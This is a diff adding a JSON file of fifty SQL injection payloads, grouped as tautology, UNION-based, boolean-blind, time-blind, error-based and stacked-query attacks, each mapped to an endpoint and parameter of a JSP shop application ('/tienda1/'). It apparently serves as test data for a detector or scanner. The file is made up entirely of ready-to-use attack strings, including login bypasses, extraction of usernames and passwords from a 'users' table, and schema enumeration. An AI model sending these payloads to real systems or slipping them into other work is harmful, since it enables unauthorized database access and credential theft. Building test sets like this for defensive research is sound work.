@@ -1,0 +1,402 @@
+[
+  {
+    "id": "SQLI-01",
+    "category": "tautology",
+    "payload": "' OR 1=1 -- ",
+    "endpoint": "/tienda1/publico/autenticar.jsp",
+    "param": "login",
+    "sqlparse_valid": true
+  },
+  {
+    "id": "SQLI-02",
+    "category": "tautology",
+    "payload": "' OR 'a'='a' -- ",
+    "endpoint": "/tienda1/publico/autenticar.jsp",
+    "param": "login",
+    "sqlparse_valid": true
+  },
+  {
+    "id": "SQLI-03",
+    "category": "tautology",
+    "payload": "admin' OR 1=1 #",
+    "endpoint": "/tienda1/publico/autenticar.jsp",
+    "param": "login",
+    "sqlparse_valid": true
+  },
+  {
+    "id": "SQLI-04",
+    "category": "tautology",
+    "payload": "' OR '1'='1' /*",
+    "endpoint": "/tienda1/publico/autenticar.jsp",
+    "param": "pwd",
+    "sqlparse_valid": true
+  },
+  {
+    "id": "SQLI-05",
+    "category": "tautology",
+    "payload": "') OR ('1'='1",
+    "endpoint": "/tienda1/publico/autenticar.jsp",
+    "param": "login",
+    "sqlparse_valid": true
+  },
+  {
+    "id": "SQLI-06",
+    "category": "tautology",
+    "payload": "1 OR 1=1",
+    "endpoint": "/tienda1/publico/anadir.jsp",
+    "param": "id",
+    "sqlparse_valid": true
+  },
+  {
+    "id": "SQLI-07",
+    "category": "tautology",
+    "payload": "' OR TRUE -- ",
+    "endpoint": "/tienda1/publico/autenticar.jsp",
+    "param": "login",
+    "sqlparse_valid": true
+  },
+  {
+    "id": "SQLI-08",
+    "category": "tautology",
+    "payload": "' OR 2>1 -- ",
+    "endpoint": "/tienda1/miembros/editar.jsp",
+    "param": "login",
+    "sqlparse_valid": true
+  },
+  {
+    "id": "SQLI-09",
+    "category": "tautology",
+    "payload": "admin') OR ('x'='x",
+    "endpoint": "/tienda1/publico/autenticar.jsp",
+    "param": "login",
+    "sqlparse_valid": true
+  },
+  {
+    "id": "SQLI-10",
+    "category": "union_select",
+    "payload": "' UNION SELECT NULL, NULL -- ",
+    "endpoint": "/tienda1/publico/buscar.jsp",
+    "param": "nombre",
+    "sqlparse_valid": true
+  },
+  {
+    "id": "SQLI-11",
+    "category": "union_select",
+    "payload": "' UNION SELECT 1, 2, 3 -- ",
+    "endpoint": "/tienda1/publico/buscar.jsp",
+    "param": "nombre",
+    "sqlparse_valid": true
+  },
+  {
+    "id": "SQLI-12",
+    "category": "union_select",
+    "payload": "' UNION ALL SELECT 1, username, password FROM users -- ",
+    "endpoint": "/tienda1/publico/buscar.jsp",
+    "param": "nombre",
+    "sqlparse_valid": true
+  },
+  {
+    "id": "SQLI-13",
+    "category": "union_select",
+    "payload": "1 UNION SELECT table_name, column_name FROM information_schema.columns -- ",
+    "endpoint": "/tienda1/publico/caracteristicas.jsp",
+    "param": "id",
+    "sqlparse_valid": true
+  },
+  {
+    "id": "SQLI-14",
+    "category": "union_select",
+    "payload": "' UNION SELECT NULL, version() -- ",
+    "endpoint": "/tienda1/publico/buscar.jsp",
+    "param": "nombre",
+    "sqlparse_valid": true
+  },
+  {
+    "id": "SQLI-15",
+    "category": "union_select",
+    "payload": "' UNION SELECT database(), user() -- ",
+    "endpoint": "/tienda1/publico/anadir.jsp",
+    "param": "nombre",
+    "sqlparse_valid": true
+  },
+  {
+    "id": "SQLI-16",
+    "category": "union_select",
+    "payload": "-1 UNION ALL SELECT 1, 2, 3, 4 -- ",
+    "endpoint": "/tienda1/publico/anadir.jsp",
+    "param": "id",
+    "sqlparse_valid": true
+  },
+  {
+    "id": "SQLI-17",
+    "category": "union_select",
+    "payload": "') UNION SELECT 1, schema_name FROM information_schema.schemata -- ",
+    "endpoint": "/tienda1/publico/buscar.jsp",
+    "param": "buscar",
+    "sqlparse_valid": true
+  },
+  {
+    "id": "SQLI-18",
+    "category": "union_select",
+    "payload": "' UNION DISTINCT SELECT 1, @@version -- ",
+    "endpoint": "/tienda1/publico/registro.jsp",
+    "param": "login",
+    "sqlparse_valid": true
+  },
+  {
+    "id": "SQLI-19",
+    "category": "boolean_blind",
+    "payload": "' AND 1=1 -- ",
+    "endpoint": "/tienda1/publico/caracteristicas.jsp",
+    "param": "id",
+    "sqlparse_valid": true
+  },
+  {
+    "id": "SQLI-20",
+    "category": "boolean_blind",
+    "payload": "' AND 1=2 -- ",
+    "endpoint": "/tienda1/publico/caracteristicas.jsp",
+    "param": "id",
+    "sqlparse_valid": true
+  },
+  {
+    "id": "SQLI-21",
+    "category": "boolean_blind",
+    "payload": "1 AND 1=1",
+    "endpoint": "/tienda1/publico/anadir.jsp",
+    "param": "id",
+    "sqlparse_valid": true
+  },
+  {
+    "id": "SQLI-22",
+    "category": "boolean_blind",
+    "payload": "' AND SUBSTRING(version(),1,1)='5' -- ",
+    "endpoint": "/tienda1/publico/buscar.jsp",
+    "param": "nombre",
+    "sqlparse_valid": true
+  },
+  {
+    "id": "SQLI-23",
+    "category": "boolean_blind",
+    "payload": "' AND ASCII(SUBSTR(database(),1,1))>64 -- ",
+    "endpoint": "/tienda1/publico/buscar.jsp",
+    "param": "nombre",
+    "sqlparse_valid": true
+  },
+  {
+    "id": "SQLI-24",
+    "category": "boolean_blind",
+    "payload": "' AND LENGTH(user())>3 -- ",
+    "endpoint": "/tienda1/publico/autenticar.jsp",
+    "param": "login",
+    "sqlparse_valid": true
+  },
+  {
+    "id": "SQLI-25",
+    "category": "boolean_blind",
+    "payload": "1 AND (SELECT COUNT(*) FROM users)>0",
+    "endpoint": "/tienda1/publico/caracteristicas.jsp",
+    "param": "id",
+    "sqlparse_valid": true
+  },
+  {
+    "id": "SQLI-26",
+    "category": "boolean_blind",
+    "payload": "' AND EXISTS(SELECT 1 FROM users WHERE login='admin') -- ",
+    "endpoint": "/tienda1/publico/autenticar.jsp",
+    "param": "login",
+    "sqlparse_valid": true
+  },
+  {
+    "id": "SQLI-27",
+    "category": "time_blind",
+    "payload": "' OR SLEEP(5) -- ",
+    "endpoint": "/tienda1/publico/autenticar.jsp",
+    "param": "login",
+    "sqlparse_valid": true
+  },
+  {
+    "id": "SQLI-28",
+    "category": "time_blind",
+    "payload": "1 AND SLEEP(5)",
+    "endpoint": "/tienda1/publico/anadir.jsp",
+    "param": "id",
+    "sqlparse_valid": true
+  },
+  {
+    "id": "SQLI-29",
+    "category": "time_blind",
+    "payload": "' AND IF(1=1, SLEEP(5), 0) -- ",
+    "endpoint": "/tienda1/publico/buscar.jsp",
+    "param": "nombre",
+    "sqlparse_valid": true
+  },
+  {
+    "id": "SQLI-30",
+    "category": "time_blind",
+    "payload": "'; WAITFOR DELAY '0:0:5' -- ",
+    "endpoint": "/tienda1/publico/autenticar.jsp",
+    "param": "login",
+    "sqlparse_valid": true
+  },
+  {
+    "id": "SQLI-31",
+    "category": "time_blind",
+    "payload": "1; WAITFOR DELAY '0:0:5'",
+    "endpoint": "/tienda1/publico/caracteristicas.jsp",
+    "param": "id",
+    "sqlparse_valid": true
+  },
+  {
+    "id": "SQLI-32",
+    "category": "time_blind",
+    "payload": "' OR pg_sleep(5) -- ",
+    "endpoint": "/tienda1/publico/buscar.jsp",
+    "param": "nombre",
+    "sqlparse_valid": true
+  },
+  {
+    "id": "SQLI-33",
+    "category": "time_blind",
+    "payload": "' AND BENCHMARK(1000000, MD5('test')) -- ",
+    "endpoint": "/tienda1/publico/registro.jsp",
+    "param": "login",
+    "sqlparse_valid": true
+  },
+  {
+    "id": "SQLI-34",
+    "category": "time_blind",
+    "payload": "' AND (SELECT CASE WHEN (1=1) THEN SLEEP(5) ELSE 0 END) -- ",
+    "endpoint": "/tienda1/publico/pagar.jsp",
+    "param": "ntc",
+    "sqlparse_valid": true
+  },
+  {
+    "id": "SQLI-35",
+    "category": "error_based",
+    "payload": "' AND EXTRACTVALUE(1, CONCAT(0x7e, version())) -- ",
+    "endpoint": "/tienda1/publico/buscar.jsp",
+    "param": "nombre",
+    "sqlparse_valid": true
+  },
+  {
+    "id": "SQLI-36",
+    "category": "error_based",
+    "payload": "' AND UPDATEXML(1, CONCAT(0x7e, user()), 1) -- ",
+    "endpoint": "/tienda1/publico/buscar.jsp",
+    "param": "nombre",
+    "sqlparse_valid": true
+  },
+  {
+    "id": "SQLI-37",
+    "category": "error_based",
+    "payload": "' AND (SELECT 1 FROM (SELECT COUNT(*), CONCAT(version(), FLOOR(RAND(0)*2)) x FROM information_schema.tables GROUP BY x) a) -- ",
+    "endpoint": "/tienda1/publico/anadir.jsp",
+    "param": "nombre",
+    "sqlparse_valid": true
+  },
+  {
+    "id": "SQLI-38",
+    "category": "error_based",
+    "payload": "1 AND CAST((SELECT version()) AS INT)=1",
+    "endpoint": "/tienda1/publico/caracteristicas.jsp",
+    "param": "id",
+    "sqlparse_valid": true
+  },
+  {
+    "id": "SQLI-39",
+    "category": "error_based",
+    "payload": "' AND CONVERT(INT, (SELECT @@version))=1 -- ",
+    "endpoint": "/tienda1/publico/autenticar.jsp",
+    "param": "login",
+    "sqlparse_valid": true
+  },
+  {
+    "id": "SQLI-40",
+    "category": "error_based",
+    "payload": "' HAVING 1=1 -- ",
+    "endpoint": "/tienda1/publico/buscar.jsp",
+    "param": "buscar",
+    "sqlparse_valid": true
+  },
+  {
+    "id": "SQLI-41",
+    "category": "error_based",
+    "payload": "' GROUP BY 1, 2, 3 HAVING 1=1 -- ",
+    "endpoint": "/tienda1/publico/buscar.jsp",
+    "param": "nombre",
+    "sqlparse_valid": true
+  },
+  {
+    "id": "SQLI-42",
+    "category": "error_based",
+    "payload": "1 ORDER BY 999 -- ",
+    "endpoint": "/tienda1/publico/anadir.jsp",
+    "param": "id",
+    "sqlparse_valid": true
+  },
+  {
+    "id": "SQLI-43",
+    "category": "stacked_comment",
+    "payload": "'; SELECT 1 -- ",
+    "endpoint": "/tienda1/publico/autenticar.jsp",
+    "param": "login",
+    "sqlparse_valid": true
+  },
+  {
+    "id": "SQLI-44",
+    "category": "stacked_comment",
+    "payload": "1; SELECT version() -- ",
+    "endpoint": "/tienda1/publico/caracteristicas.jsp",
+    "param": "id",
+    "sqlparse_valid": true
+  },
+  {
+    "id": "SQLI-45",
+    "category": "stacked_comment",
+    "payload": "'; SELECT current_user -- ",
+    "endpoint": "/tienda1/miembros/editar.jsp",
+    "param": "login",
+    "sqlparse_valid": true
+  },
+  {
+    "id": "SQLI-46",
+    "category": "stacked_comment",
+    "payload": "1; SELECT 1, 2, 3 /* end */",
+    "endpoint": "/tienda1/publico/anadir.jsp",
+    "param": "id",
+    "sqlparse_valid": true
+  },
+  {
+    "id": "SQLI-47",
+    "category": "stacked_comment",
+    "payload": "admin'/*comment*/OR/*comment*/'1'='1",
+    "endpoint": "/tienda1/publico/autenticar.jsp",
+    "param": "login",
+    "sqlparse_valid": true
+  },
+  {
+    "id": "SQLI-48",
+    "category": "stacked_comment",
+    "payload": "'/**/UNION/**/SELECT/**/1,2 -- ",
+    "endpoint": "/tienda1/publico/buscar.jsp",
+    "param": "nombre",
+    "sqlparse_valid": true
+  },
+  {
+    "id": "SQLI-49",
+    "category": "stacked_comment",
+    "payload": "'; SELECT table_name FROM information_schema.tables LIMIT 1 -- ",
+    "endpoint": "/tienda1/publico/registro.jsp",
+    "param": "email",
+    "sqlparse_valid": true
+  },
+  {
+    "id": "SQLI-50",
+    "category": "stacked_comment",
+    "payload": "1; SELECT COUNT(*) FROM information_schema.schemata #",
+    "endpoint": "/tienda1/publico/pagar.jsp",
+    "param": "ntc",
+    "sqlparse_valid": true
+  }
+]
